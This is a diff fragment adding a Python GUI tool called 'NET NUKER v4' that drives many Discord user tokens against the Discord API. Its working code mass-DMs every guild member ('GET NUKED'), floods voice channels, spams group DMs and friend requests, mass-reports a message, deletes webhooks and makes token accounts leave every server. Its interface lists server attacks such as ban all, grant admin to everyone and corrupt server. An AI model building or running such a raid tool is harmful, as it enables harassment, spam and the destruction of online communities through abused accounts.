+                await asyncio.sleep(0.6)
+        self.log("ping complete", "s")
+
+    async def dm_members(self, guild_id, message):
+        gid = guild_id.strip()
+        if not gid:
+            self.log("need server ID", "w"); return
+        msg = message.strip() or "GET NUKED ðŸ’€"
+        self.log(f"DM bombing {gid} with {len(self.valid)} tokens", "i")
+        sent = 0
+        async with aiohttp.ClientSession() as session:
+            members = []
+            t0 = self.valid[0]
+            try:
+                async with session.get(
+                    f"{DISCORD_API}/guilds/{gid}/members?limit=1000",
+                    headers=self._headers(t0)) as resp:
+                    if resp.status == 200:
+                        data = await resp.json()
+                        members = [m["user"]["id"] for m in data if not m["user"].get("bot")]
+                        self.log(f"found {len(members)} members to DM", "i")
+                    else:
+                        self.log(f"member list fail ({resp.status})", "e"); return
+            except Exception as e:
+                self.log(f"member fetch error: {e}", "e"); return
+
+            for idx, uid in enumerate(members):
+                t = self.valid[idx % len(self.valid)]
+                tag = f"[{idx+1}/{len(members)}]"
+                for attempt in range(2):
+                    try:
+                        async with session.post(f"{DISCORD_API}/users/@me/channels",
+                                                headers=self._headers(t),
+                                                json={"recipient_id": uid}) as resp:
+                            if resp.status != 200:
+                                if await self._handle_rate_limit(resp, tag):
+                                    continue
+                                self.log(f"  {tag} DM open fail", "e"); break
+                            dm = await resp.json()
+                            dm_id = dm["id"]
+
+                        async with session.post(f"{DISCORD_API}/channels/{dm_id}/messages",
+                                                headers=self._headers(t),
+                                                json={"content": msg}) as resp:
+                            if resp.status in (200, 201):
+                                self.log(f"  {tag} sent  ok", "s")
+                                sent += 1; break
+                            elif await self._handle_rate_limit(resp, tag):
+                                continue
+                            else:
+                                reason = await self._error_reason(resp)
+                                self.log(f"  {tag} fail — {reason}", "e"); break
+                    except Exception as e:
+                        self.log(f"  {tag} error: {e}", "e"); break
+                await asyncio.sleep(1.5)
+        self.log(f"DM done — {sent}/{len(members)} sent", "s" if sent else "w")
+
+    async def set_status(self, custom_text):
+        text = custom_text.strip() or "nuked"
+        self.log(f"setting status â†’ '{text}' on {len(self.valid)} tokens", "i")
+        ok = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                payload = {
+                    "custom_status": {
+                        "text": text,
+                        "emoji_name": "ðŸ’€"
+                    }
+                }
+                try:
+                    async with session.patch(f"{DISCORD_API}/users/@me/settings",
+                                             headers=self._headers(t),
+                                             json=payload) as resp:
+                        if resp.status == 200:
+                            self.log(f"  {tag} status set  ok", "s"); ok += 1
+                        elif await self._handle_rate_limit(resp, tag):
+                            pass
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(0.5)
+        self.log(f"status done — {ok}/{len(self.valid)}", "s" if ok else "w")
+
+    async def webhook_nuke(self, channel_id):
+        cid = channel_id.strip()
+        if not cid:
+            self.log("need channel ID", "w"); return
+        self.log(f"nuking webhooks in {cid}", "i")
+        deleted = 0
+        async with aiohttp.ClientSession() as session:
+            t = self.valid[0]
+            try:
+                async with session.get(f"{DISCORD_API}/channels/{cid}/webhooks",
+                                       headers=self._headers(t)) as resp:
+                    if resp.status != 200:
+                        self.log(f"webhook list fail ({resp.status})", "e"); return
+                    hooks = await resp.json()
+                    self.log(f"found {len(hooks)} webhooks", "i")
+            except Exception as e:
+                self.log(f"webhook fetch error: {e}", "e"); return
+
+            for wh in hooks:
+                try:
+                    async with session.delete(f"{DISCORD_API}/webhooks/{wh['id']}",
+                                              headers=self._headers(t)) as resp:
+                        if resp.status == 204:
+                            self.log(f"  deleted {wh.get('name', '?')}  ok", "s")
+                            deleted += 1
+                        else:
+                            self.log(f"  fail {wh.get('name', '?')} ({resp.status})", "e")
+                except Exception as e:
+                    self.log(f"  error: {e}", "e")
+                await asyncio.sleep(0.4)
+        self.log(f"webhook nuke done — {deleted} deleted", "s" if deleted else "w")
+
+    async def token_info(self):
+        self.log(f"fetching info for {len(self.valid)} tokens", "i")
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                try:
+                    async with session.get(f"{DISCORD_API}/users/@me",
+                                           headers=self._headers(t)) as resp:
+                        if resp.status == 200:
+                            d = await resp.json()
+                            name = d.get("username", "?")
+                            disc = d.get("discriminator", "0")
+                            nitro = "yes" if d.get("premium_type", 0) > 0 else "no"
+                            phone = "yes" if d.get("phone") else "no"
+                            email = "yes" if d.get("verified") else "no"
+                            mfa = "yes" if d.get("mfa_enabled") else "no"
+                            self.log(
+                                f"  {tag} {name}#{disc} | nitro:{nitro} phone:{phone} "
+                                f"email:{email} 2fa:{mfa}",
+                                "s")
+                        else:
+                            self.log(f"  {tag} fail ({resp.status})", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(0.3)
+        self.log("info check done", "s")
+
+    async def mass_report(self, guild_id, channel_id, message_id):
+        gid = guild_id.strip()
+        cid = channel_id.strip()
+        mid = message_id.strip()
+        if not all([gid, cid, mid]):
+            self.log("need server ID, channel ID, and message ID", "w"); return
+        self.log(f"reporting msg {mid} with {len(self.valid)} tokens", "i")
+        reported = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                payload = {
+                    "channel_id": cid,
+                    "guild_id": gid,
+                    "message_id": mid,
+                    "reason": 0
+                }
+                try:
+                    async with session.post(f"{DISCORD_API}/report",
+                                            headers=self._headers(t),
+                                            json=payload) as resp:
+                        if resp.status in (200, 201, 204):
+                            self.log(f"  {tag} reported  ok", "s")
+                            reported += 1
+                        elif await self._handle_rate_limit(resp, tag):
+                            pass
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(1.0)
+        self.log(f"report done — {reported}/{len(self.valid)}", "s" if reported else "w")
+
+    async def vc_flood(self, guild_id):
+        gid = guild_id.strip()
+        if not gid:
+            self.log("need server ID", "w"); return
+        self.log(f"flooding voice channels with {len(self.valid)} tokens", "i")
+        async with aiohttp.ClientSession() as session:
+            t0 = self.valid[0]
+            try:
+                async with session.get(f"{DISCORD_API}/guilds/{gid}/channels",
+                                       headers=self._headers(t0)) as resp:
+                    if resp.status != 200:
+                        self.log(f"channel list fail ({resp.status})", "e"); return
+                    channels = await resp.json()
+                    vcs = [c for c in channels if c["type"] == 2]
+                    if not vcs:
+                        self.log("no voice channels found", "w"); return
+                    self.log(f"found {len(vcs)} voice channels", "i")
+            except Exception as e:
+                self.log(f"error: {e}", "e"); return
+
+        joined = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                vc = vcs[i % len(vcs)]
+                tag = f"[{i+1}/{len(self.valid)}]"
+                try:
+                    async with session.patch(
+                        f"{DISCORD_API}/guilds/{gid}/members/@me",
+                        headers=self._headers(t),
+                        json={"channel_id": vc["id"]}) as resp:
+                        if resp.status == 200:
+                            self.log(f"  {tag} â†’ {vc.get('name', vc['id'])}  ok", "s")
+                            joined += 1
+                        elif await self._handle_rate_limit(resp, tag):
+                            pass
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(0.5)
+        self.log(f"VC flood done — {joined}/{len(self.valid)}", "s" if joined else "w")
+
+    async def account_nuke(self):
+        self.log(f"nuking {len(self.valid)} token accounts...", "i")
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                try:
+                    async with session.get(f"{DISCORD_API}/users/@me/guilds",
+                                           headers=self._headers(t)) as resp:
+                        if resp.status != 200:
+                            self.log(f"  {tag} guild list fail", "e"); continue
+                        guilds = await resp.json()
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e"); continue
+                left = 0
+                for g in guilds:
+                    try:
+                        async with session.delete(
+                            f"{DISCORD_API}/users/@me/guilds/{g['id']}",
+                            headers=self._headers(t)) as resp:
+                            if resp.status == 204:
+                                left += 1
+                            elif await self._handle_rate_limit(resp, tag):
+                                pass
+                    except:
+                        pass
+                    await asyncio.sleep(0.3)
+                self.log(f"  {tag} left {left}/{len(guilds)} servers", "s")
+        self.log("account nuke complete", "s")
+
+    async def bio_change(self, bio_text):
+        self.log(f"changing bio on {len(self.valid)} tokens", "i")
+        changed = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                try:
+                    async with session.patch(
+                        f"{DISCORD_API}/users/@me",
+                        headers=self._headers(t),
+                        json={"bio": bio_text}) as resp:
+                        if resp.status == 200:
+                            self.log(f"  {tag} bio set  ok", "s")
+                            changed += 1
+                        elif await self._handle_rate_limit(resp, tag):
+                            pass
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(0.5)
+        self.log(f"bio change done — {changed}/{len(self.valid)}", "s" if changed else "w")
+
+    async def mass_friend_req(self, username):
+        self.log(f"sending friend reqs to {username} from {len(self.valid)} tokens", "i")
+        sent = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid):
+                tag = f"[{i+1}/{len(self.valid)}]"
+                try:
+                    async with session.post(
+                        f"{DISCORD_API}/users/@me/relationships",
+                        headers=self._headers(t),
+                        json={"username": username}) as resp:
+                        if resp.status in (200, 204):
+                            self.log(f"  {tag} friend req sent  ok", "s")
+                            sent += 1
+                        elif await self._handle_rate_limit(resp, tag):
+                            pass
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(1.0)
+        self.log(f"friend spam done — {sent}/{len(self.valid)}", "s" if sent else "w")
+
+    async def group_spam(self, target_user_id, msg):
+        self.log(f"group spamming user {target_user_id}", "i")
+        created = 0
+        async with aiohttp.ClientSession() as session:
+            for i, t in enumerate(self.valid[:20]):
+                tag = f"[{i+1}]"
+                try:
+                    async with session.post(
+                        f"{DISCORD_API}/users/@me/channels",
+                        headers=self._headers(t),
+                        json={"recipients": [target_user_id]}) as resp:
+                        if resp.status in (200, 201):
+                            ch = await resp.json()
+                            ch_id = ch["id"]
+                            for j in range(5):
+                                await session.post(
+                                    f"{DISCORD_API}/channels/{ch_id}/messages",
+                                    headers=self._headers(t),
+                                    json={"content": msg})
+                                await asyncio.sleep(0.3)
+                            created += 1
+                            self.log(f"  {tag} group DM spam  ok", "s")
+                        else:
+                            reason = await self._error_reason(resp)
+                            self.log(f"  {tag} fail — {reason}", "e")
+                except Exception as e:
+                    self.log(f"  {tag} error: {e}", "e")
+                await asyncio.sleep(0.5)
+        self.log(f"group spam done — {created} DMs", "s" if created else "w")
+
+
+BG       = "#0c0a12"
+BG2      = "#100d1a"
+SURFACE  = "#130f20"
+CARD     = "#1a1528"
+CARD2    = "#201a32"
+BORDER   = "#2a2040"
+BORDER2  = "#3a2e58"
+
+FG       = "#ede8f5"
+DIM      = "#9088b8"
+DIM2     = "#6a6490"
+
+GOLD     = "#f5c542"
+GOLD2    = "#d4a017"
+GOLD3    = "#ffd76e"
+PURPLE_A = "#9d4edd"
+PURPLE_B = "#7b2fbe"
+PURP_DIM = "#3b1f6a"
+
+RED      = "#f04060"
+GREEN    = "#2ecc71"
+YELLOW   = GOLD
+CYAN     = "#56cfe1"
+PURPLE   = PURPLE_A
+ORANGE   = "#f08030"
+PINK     = "#e040a0"
+BLUE     = "#4488ff"
+INDIGO   = "#7060e0"
+
+_PLATFORM = sys.platform
+FONT      = "SF Mono" if _PLATFORM == "darwin" else "Consolas"
+
+
+class App(ctk.CTk):
+    def __init__(self):
+        super().__init__()
+        self.tk.call('tk', 'scaling', 1.0)
+        ctk.set_appearance_mode("dark")
+        ctk.set_default_color_theme("dark-blue")
+
+        self.title("NET NUKER")
+        self.geometry("1260x840")
+        self.minsize(980, 640)
+        self.configure(fg_color=BG)
+
+        self.engine  = NukerBot(self._log, self._set_status)
+        self.raider  = TokenRaider(lambda msg, tag="n": self._raid_log(msg, tag))
+        self.cfg     = load_config()
+
+        self.selected_guild_id = None
+        self._guild_map        = {}
+        self._guild_members    = {}
+        self._active_tab       = "nuker"
+        self._tab_btns         = {}
+        self._panels           = {}
+        self._action_count     = 0
+        self._log_lines        = 0
+        self._start_time       = time.time()
+
+        self._build()
+        self._start_uptime_tick()
+        self._bind_shortcuts()
+
+    def _bind_shortcuts(self):
+        mod = "Command" if sys.platform == "darwin" else "Control"
+        self.bind(f"<{mod}-e>", lambda e: self._export_log())
+        self.bind(f"<{mod}-l>", lambda e: self._clear())
+        self.bind(f"<{mod}-1>", lambda e: self._switch_tab("nuker"))
+        self.bind(f"<{mod}-2>", lambda e: self._switch_tab("raider"))
+        self.bind(f"<{mod}-3>", lambda e: self._switch_tab("chat"))
+        self.bind(f"<{mod}-4>", lambda e: self._switch_tab("config"))
+        self.bind("<Escape>",   self._stop_all)
+
+    def _build(self):
+        self.grid_rowconfigure(2, weight=1)
+        self.grid_columnconfigure(0, weight=1)
+        self._build_topbar()
+        self._build_tabbar()
+        self._build_body()
+        self._build_statusbar()
+        self._bind_scroll()
+
+    def _build_topbar(self):
+        bar = ctk.CTkFrame(self, height=44, fg_color=SURFACE, corner_radius=0)
+        bar.grid(row=0, column=0, sticky="ew")
+        bar.grid_propagate(False)
+        bar.grid_columnconfigure(1, weight=1)
+
+        logo = ctk.CTkFrame(bar, fg_color="transparent")
+        logo.grid(row=0, column=0, padx=14, pady=8, sticky="w")
+        ctk.CTkLabel(logo, text="NET",   font=(FONT, 18, "bold"), text_color=GOLD    ).pack(side="left")
+        ctk.CTkLabel(logo, text="NUKER", font=(FONT, 18, "bold"), text_color=PURPLE_A).pack(side="left")
+        ctk.CTkLabel(logo, text=" v4",   font=(FONT, 9,  "bold"), text_color=DIM2,
+                     fg_color=CARD2, corner_radius=5, width=28, height=16).pack(side="left", padx=(8, 0))
+
+        right = ctk.CTkFrame(bar, fg_color="transparent")
+        right.grid(row=0, column=2, padx=10, pady=6, sticky="e")
+
+        self.status_dot = ctk.CTkLabel(right, text="●", font=(FONT, 11), text_color=RED, width=16)
+        self.status_dot.pack(side="left", padx=(0, 4))
+        self.status_lbl = ctk.CTkLabel(right, text="offline", font=(FONT, 10), text_color=DIM)
+        self.status_lbl.pack(side="left", padx=(0, 14))
+
+        self.server_menu = ctk.CTkOptionMenu(
+            right, values=["not connected"], command=self._on_server_select,
+            font=(FONT, 10), dropdown_font=(FONT, 10), height=32, corner_radius=8,
+            width=200, fg_color=CARD2, button_color=BORDER2, button_hover_color=PURP_DIM,
+            text_color=DIM, dropdown_fg_color=CARD, dropdown_hover_color=CARD2,
+            dropdown_text_color=FG, dynamic_resizing=False)
+        self.server_menu.pack(side="left")
+
+        ctk.CTkFrame(self, height=1, fg_color=GOLD2, corner_radius=0).grid(
+            row=0, column=0, sticky="sew")
+
+    def _build_tabbar(self):
+        bar = ctk.CTkFrame(self, height=34, fg_color=BG2, corner_radius=0)
+        bar.grid(row=1, column=0, sticky="ew")
+        bar.grid_propagate(False)
+
+        inner = ctk.CTkFrame(bar, fg_color="transparent")
+        inner.pack(side="left", padx=16)
+
+        _tabs = [
+            ("nuker",  "NUKER",  GOLD),
+            ("raider", "RAIDER", PURPLE_A),
+            ("chat",   "CHAT",   GREEN),
+            ("config", "CONFIG", CYAN),
+        ]
+        for key, label, accent in _tabs:
+            btn = ctk.CTkButton(
+                inner, text=label, font=(FONT, 11, "bold"), height=34,
+                corner_radius=0, width=110, fg_color="transparent",
+                hover_color=CARD, text_color=DIM2,
+                command=lambda k=key: self._switch_tab(k))
+            btn.pack(side="left")
+            btn._accent = accent
+            self._tab_btns[key] = btn
+
+        ctk.CTkFrame(self, height=1, fg_color=BORDER, corner_radius=0).grid(
+            row=1, column=0, sticky="sew")
+        self._highlight_tab("nuker")
+
+    def _highlight_tab(self, key):
+        for k, btn in self._tab_btns.items():
+            if k == key:
+                btn.configure(fg_color=CARD, text_color=btn._accent)
+            else:
+                btn.configure(fg_color="transparent", text_color=DIM2)
+
+    def _switch_tab(self, key):
+        if key == self._active_tab:
+            return
+        self._active_tab = key
+        self._highlight_tab(key)
+        for p in self._panels.values():
+            p.grid_forget()
+        if key in self._panels:
+            self._panels[key].grid(row=0, column=0, sticky="nsew")
+
+    def _build_body(self):
+        body = ctk.CTkFrame(self, fg_color=BG, corner_radius=0)
+        body.grid(row=2, column=0, sticky="nsew")
+        body.grid_rowconfigure(0, weight=1)
+        body.grid_columnconfigure(0, weight=1)
+        self._body = body
+        self._build_nuker_panel()
+        self._build_raider_panel()
+        self._build_chat_panel()
+        self._build_config_panel()
+        self._panels["nuker"].grid(row=0, column=0, sticky="nsew")
+
+    def _build_nuker_panel(self):
+        panel = ctk.CTkFrame(self._body, fg_color=BG, corner_radius=0)
+        self._panels["nuker"] = panel
+        panel.grid_rowconfigure(0, weight=1)
+        panel.grid_columnconfigure(0, weight=4, minsize=440)
+        panel.grid_columnconfigure(1, weight=1, minsize=240)
+
+        left = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        left.grid(row=0, column=0, sticky="nsew", padx=(0, 1))
+        sc = ctk.CTkScrollableFrame(left, fg_color=BG, corner_radius=0,
+                                     scrollbar_button_color=BORDER2,
+                                     scrollbar_button_hover_color=PURPLE_B)
+        sc.pack(fill="both", expand=True, padx=0, pady=0)
+
+        self._section(sc, "CONNECTION", GREEN, "").pack(fill="x", pady=(0, 4))
+        conn = self._last_card
+        ef = ctk.CTkFrame(conn, fg_color="transparent")
+        ef.pack(fill="x", padx=10, pady=(0, 4))
+        self.tok = ctk.CTkEntry(ef, placeholder_text="paste bot token here",
+                                fg_color=BG2, border_color=BORDER2, border_width=1,
+                                text_color=FG, font=(FONT, 11), height=28,
+                                corner_radius=6, show="•")
+        self.tok.pack(fill="x")
+        if self.cfg.get("bot_token"):
+            self.tok.insert(0, self.cfg["bot_token"])
+        bf = ctk.CTkFrame(conn, fg_color="transparent")
+        bf.pack(fill="x", padx=10, pady=(0, 4))
+        self._gold_btn(bf, "CONNECT", self._connect).pack(
+            side="left", fill="x", expand=True, padx=(0, 4))
+        self._ghost_btn(bf, "Disconnect", self._disconnect).pack(
+            side="right", fill="x", expand=True, padx=(4, 0))
+
+        self._section(sc, "TARGET", GOLD, "").pack(fill="x", pady=(0, 4))
+        tgt = self._last_card
+        ti = ctk.CTkFrame(tgt, fg_color="transparent")
+        ti.pack(fill="x", padx=10, pady=(0, 2))
+        self.target_menu = ctk.CTkOptionMenu(
+            ti, values=["not connected"], command=self._on_target_select,
+            font=(FONT, 11), dropdown_font=(FONT, 10), height=28, corner_radius=6,
+            fg_color=BG2, button_color=BORDER2, button_hover_color=PURP_DIM,
+            text_color=DIM, dropdown_fg_color=CARD, dropdown_hover_color=CARD2,
+            dropdown_text_color=FG, dynamic_resizing=False)
+        self.target_menu.pack(fill="x")
+        ti2 = ctk.CTkFrame(tgt, fg_color="transparent")
+        ti2.pack(fill="x", padx=10, pady=(1, 4))
+        self.tgt_id_lbl = ctk.CTkLabel(ti2, text="ID: —", font=(FONT, 9),
+                                        text_color=DIM2, anchor="w")
+        self.tgt_id_lbl.pack(side="left")
+        self.tgt_members_lbl = ctk.CTkLabel(ti2, text="", font=(FONT, 9),
+                                             text_color=DIM2, anchor="e")
+        self.tgt_members_lbl.pack(side="right")
+
+        self._section(sc, "ATTACKS", RED, "").pack(fill="x", pady=(0, 4))
+        atk = self._last_card
+        ag = ctk.CTkFrame(atk, fg_color="transparent")
+        ag.pack(fill="x", padx=8, pady=(0, 4))
+        attacks = [
+            ("NUKE ALL",       "nuke",          RED,      "Delete everything, rename, ban all"),
+            ("BAN ALL",       "banall",         ORANGE,   "Ban every member"),
+            ("KICK ALL",      "kick_all",       ORANGE,   "Kick every member"),
+            ("ROLE SPAM",     "role_spam",      PURPLE_A, "Flood with random roles"),
+            ("MASS DM",       "mass_dm",        PINK,     "DM every member"),
+            ("WEBHOOK SPAM",  "webhook_spam",   CYAN,     "Spam via webhooks"),
+            ("NICK ALL",      "nick_all",       BLUE,     "Rename everyone"),
+            ("CHAN FLOOD",    "channel_flood",  INDIGO,   "Create flood of channels"),
+            ("MENTION STORM", "mention_storm",  GOLD,     "Spam @everyone in all channels"),
+            ("SLOWMODE",      "slowmode_lock",  INDIGO,   "Max slowmode on all channels"),
+            ("GRANT ADMIN",   "grant_admin",    PURPLE_A, "Give admin to everyone"),
+            ("CORRUPT SVR",  "corrupt",         RED,      "Trash server name, icon, settings"),
+        ]
+        for i, (label, action, color, tip) in enumerate(attacks):
+            r, c = divmod(i, 2)
+            btn = self._accent_btn(ag, label, lambda a=action: self._action(a), color)
+            btn.grid(row=r, column=c, padx=3, pady=4, sticky="ew")
+            self._tip(btn, tip)
+
+        self._section(sc, "TOOLS", CYAN, "").pack(fill="x", pady=(0, 4))
+        tls = self._last_card
+        tg = ctk.CTkFrame(tls, fg_color="transparent")
+        tg.pack(fill="x", padx=10, pady=(0, 4))
+        tg.columnconfigure((0, 1, 2), weight=1)
+        tools = [
+            ("Del Channels", "del_channels", "Delete every channel"),
+            ("Del Roles",    "del_roles",    "Delete every role"),
+            ("Create Chans", "mk_channels",  "Spam-create channels"),
+            ("Spam Msgs",    "spam",         "Flood all channels"),
+            ("Del Emojis",   "del_emojis",   "Remove all custom emojis"),
+            ("Del Stickers", "del_stickers", "Remove all stickers"),
+            ("Del Invites",  "del_invites",  "Revoke all invite links"),
+            ("Unban All",    "unban_all",    "Unban every user"),
+            ("Prune",        "prune",        "Prune inactive members"),
+            ("Server Info",  "server_info",  "Print server info to log"),
+            ("Reset",        "reset",        "Restore basic structure"),
+        ]
+        for i, (label, action, tip) in enumerate(tools):
+            r, c = divmod(i, 3)
+            btn = ctk.CTkButton(
+                tg, text=label, command=lambda a=action: self._action(a),
+                font=(FONT, 9), height=32, corner_radius=6,
+                fg_color="transparent", hover_color=CARD2,
+                text_color=FG, border_width=1, border_color=BORDER, anchor="w")
+            btn.grid(row=r, column=c, padx=2, pady=2, sticky="ew")
+            self._tip(btn, tip)
+
+        rf = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        rf.grid(row=0, column=1, sticky="nsew")
+        lw = ctk.CTkFrame(rf, fg_color=BG, corner_radius=0)
+        lw.pack(fill="both", expand=True, padx=(0, 6), pady=6)
+        self._build_log(lw)
+
+    def _build_raider_panel(self):
+        panel = ctk.CTkFrame(self._body, fg_color=BG, corner_radius=0)
+        self._panels["raider"] = panel
+        panel.grid_rowconfigure(0, weight=1)
+        panel.grid_columnconfigure(0, weight=1)
+        panel.grid_columnconfigure(1, weight=1)
+
+        lf = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        lf.grid(row=0, column=0, sticky="nsew", padx=(6, 2), pady=6)
+        lf.grid_rowconfigure(0, weight=1)
+        lf.grid_columnconfigure(0, weight=1)
+
+        tc = self._card(lf)
+        tc.grid(row=0, column=0, sticky="nsew")
+        tc.grid_rowconfigure(1, weight=1)
+        tc.grid_columnconfigure(0, weight=1)
+
+        hdr = ctk.CTkFrame(tc, fg_color="transparent")
+        hdr.grid(row=0, column=0, sticky="ew", padx=12, pady=(8, 0))
+        ctk.CTkLabel(hdr, text="TOKENS", font=(FONT, 13, "bold"), text_color=PURPLE_A).pack(side="left")
+        ctk.CTkLabel(hdr, text="  one per line", font=(FONT, 9), text_color=DIM2).pack(side="left", padx=(4, 0))
+        self._raider_count_lbl = ctk.CTkLabel(
+            hdr, text="0 valid", font=(FONT, 9, "bold"),
+            text_color=DIM2, fg_color=CARD2, corner_radius=6, width=58, height=20)
+        self._raider_count_lbl.pack(side="right")
+
+        self._token_box = ctk.CTkTextbox(
+            tc, fg_color=BG, text_color=FG, font=(FONT, 10),
+            corner_radius=8, border_width=1, border_color=BORDER,
+            scrollbar_button_color=BORDER2,
+            scrollbar_button_hover_color=PURPLE_B, wrap="none")
+        self._token_box.grid(row=1, column=0, sticky="nsew", padx=10, pady=(6, 4))
+
+        bf = ctk.CTkFrame(tc, fg_color="transparent")
+        bf.grid(row=2, column=0, sticky="ew", padx=10, pady=(0, 8))
+        self._gold_btn(bf, "Check Tokens", self._raid_check_tokens).pack(
+            side="left", fill="x", expand=True, padx=(0, 3))
+        self._ghost_btn(bf, "Load File", self._raid_load_file).pack(
+            side="right", fill="x", expand=True, padx=(3, 0))
+
+        rf = ctk.CTkFrame(panel, fg_color=BG, corner_radius=0)
+        rf.grid(row=0, column=1, sticky="nsew", padx=(2, 6), pady=6)
+        rf.grid_rowconfigure(0, weight=1)
+        rf.grid_columnconfigure(0, weight=1)
+
+        rsc = ctk.CTkScrollableFrame(rf, fg_color=BG, corner_radius=0,
+                                      scrollbar_button_color=BORDER2,
+                                      scrollbar_button_hover_color=PURPLE_B)
+        rsc.grid(row=0, column=0, sticky="nsew")
+
+        self._section(rsc, "TARGETS", PURPLE_A, "").pack(fill="x", pady=(0, 4))
+        tgt = self._last_card
+        ti = ctk.CTkFrame(tgt, fg_color="transparent")
+        ti.pack(fill="x", padx=10, pady=(0, 6))
+
+        def _picker_row(parent, label, color, attr_menu, attr_store, attr_map, cb, refresh_cb):
+            ctk.CTkLabel(parent, text=label, font=(FONT, 8, "bold"), text_color=color).pack(anchor="w", pady=(4, 1))
+            row = ctk.CTkFrame(parent, fg_color="transparent")
+            row.pack(fill="x", pady=(0, 4))
+            menu = ctk.CTkOptionMenu(
+                row, values=["—"], command=cb,
+                font=(FONT, 10), dropdown_font=(FONT, 10), height=32, corner_radius=8,
+                fg_color=BG2, button_color=BORDER2, button_hover_color=PURP_DIM,
+                text_color=DIM, dropdown_fg_color=CARD, dropdown_hover_color=CARD2,
+                dropdown_text_color=FG, dynamic_resizing=False)
+            menu.pack(side="left", fill="x", expand=True, padx=(0, 4))
+            ctk.CTkButton(row, text="↺", width=32, height=32, corner_radius=8,
+                          font=(FONT, 12), fg_color=CARD2, hover_color=PURP_DIM,
+                          text_color=GOLD, command=refresh_cb).pack(side="right")
+            hidden = ctk.CTkEntry(parent, height=0, width=0)
+            hidden.pack_forget()
+            setattr(self, attr_menu,  menu)
+            setattr(self, attr_store, hidden)
+            setattr(self, attr_map,   {})
+
+        _picker_row(ti, "Server",  GOLD,     "_raid_server_menu",  "_raid_guild",
+                    "_raid_guild_map",   self._on_raid_server_pick,  self._raid_refresh_servers)
+        _picker_row(ti, "Channel", CYAN,     "_raid_channel_menu", "_raid_channel",
+                    "_raid_channel_map", self._on_raid_channel_pick, self._raid_refresh_channels)
+        _picker_row(ti, "Message", PURPLE_A, "_raid_msg_menu",     "_raid_msgid",
+                    "_raid_msg_map",     self._on_raid_msg_pick,     self._raid_refresh_messages)
+
+        ip = ctk.CTkFrame(ti, fg_color=CARD2, corner_radius=8)
+        ip.pack(fill="x", pady=(4, 8))
+        self._raid_ids_lbl = ctk.CTkLabel(ip, text="  srv: —  |  ch: —  |  msg: —",
+                                           font=(FONT, 8), text_color=DIM2, anchor="w")
+        self._raid_ids_lbl.pack(fill="x", padx=10, pady=6)
+
+        eg = ctk.CTkFrame(ti, fg_color="transparent")
+        eg.pack(fill="x")
+        eg.columnconfigure((0, 1), weight=1)
+        for i, (lbl, attr, ph, default) in enumerate([
+            ("Invite Code",  "_raid_invite", "discord.gg/xxx", ""),
+            ("Spam Message", "_raid_msg",    "spam text",      ""),
+            ("Nickname",     "_raid_nick",   "NUKED",          ""),
+            ("Spam Count",   "_raid_count",  "10",             "10"),
+        ]):
+            r, c = divmod(i, 2)
+            cell = ctk.CTkFrame(eg, fg_color="transparent")
+            cell.grid(row=r, column=c, padx=3, pady=3, sticky="ew")
+            ctk.CTkLabel(cell, text=lbl, font=(FONT, 8), text_color=DIM2).pack(anchor="w")
+            e = ctk.CTkEntry(cell, placeholder_text=ph, fg_color=BG2,
+                             border_color=BORDER, border_width=1, text_color=FG,
+                             font=(FONT, 10), height=30, corner_radius=6)
+            e.pack(fill="x")
+            if default: e.insert(0, default)
+            setattr(self, attr, e)
+
+        self._section(rsc, "RAID ACTIONS", RED, "").pack(fill="x", pady=(0, 4))
+        rac = self._last_card
+        rg = ctk.CTkFrame(rac, fg_color="transparent")
+        rg.pack(fill="x", padx=10, pady=(0, 6))
+        rg.columnconfigure((0, 1), weight=1)
+
+        raid_actions = [
+            ("Spam Channel",  self._raid_spam,        ORANGE,   "Flood a channel with messages"),
+            ("Mass Ping",     self._raid_mass_ping,   RED,      "Spam @everyone from all tokens"),
+            ("Thread Spam",   self._raid_threads,     PINK,     "Create threads in a channel"),
+            ("React Spam",    self._raid_react,       GOLD,     "React to a message with emojis"),
+            ("Change Nicks",  self._raid_nicks,       CYAN,     "Change token nicknames"),
+            ("Token Info",    self._raid_info,        BLUE,     "Show info about each token"),
+            ("VC Flood",      self._raid_vc_flood,    INDIGO,   "Join voice channels"),
+            ("Leave Server",  self._raid_leave,       DIM,      "Leave the selected server"),
+        ]
+        for i, (label, cmd, color, tip) in enumerate(raid_actions):
+            r, c = divmod(i, 2)
+            btn = self._accent_btn(rg, label, cmd, color)
+            btn.grid(row=r, column=c, padx=3, pady=3, sticky="ew")
+            self._tip(btn, tip)
+
+        self._section(rsc, "RAID LOG", PURPLE_A, "").pack(fill="x", pady=(0, 4))
+        rlc = self._last_card
